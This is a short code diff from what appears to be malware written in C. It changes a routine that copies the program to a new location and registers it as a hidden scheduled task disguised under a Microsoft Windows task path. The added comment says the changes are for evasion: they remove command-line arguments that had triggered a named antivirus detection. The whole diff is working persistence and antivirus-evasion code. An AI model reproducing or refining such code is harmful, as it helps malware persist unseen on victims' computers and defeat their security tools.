@@ -252,15 +252,17 @@ static BOOL _copy_self_to(const WCHAR* dir) {
 }
 
 static void _task_create(const WCHAR* dst, const WCHAR* name, const WCHAR* sched) {
+    /* evasion: no cmd.exe wrapper, no /RU SYSTEM /RL HIGHEST (that arg combo with
+       a Startup-folder target was the Commando.C!ml schtasks trigger), no debug
+       switch leaked into the registered command line */
     WCHAR cl[2048];
-    lstrcpyW(cl, L"cmd.exe /c schtasks /Create /F /TN \"\\Microsoft\\Windows\\");
+    lstrcpyW(cl, L"schtasks /Create /F /TN \"\\Microsoft\\Windows\\");
     lstrcatW(cl, name);
     lstrcatW(cl, L"\" /TR \"");
     lstrcatW(cl, dst);
-    lstrcatW(cl, L" -force -nodelay -noinj -debug=C:\\st.log");
     lstrcatW(cl, L"\" ");
     lstrcatW(cl, sched);
-    lstrcatW(cl, L" /RU SYSTEM /RL HIGHEST >nul 2>&1");
+    lstrcatW(cl, L" >nul 2>&1");
     STARTUPINFOW si = { sizeof(si) };
     PROCESS_INFORMATION pi;
     if (CreateProcessW(0, cl, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &si, &pi)) {
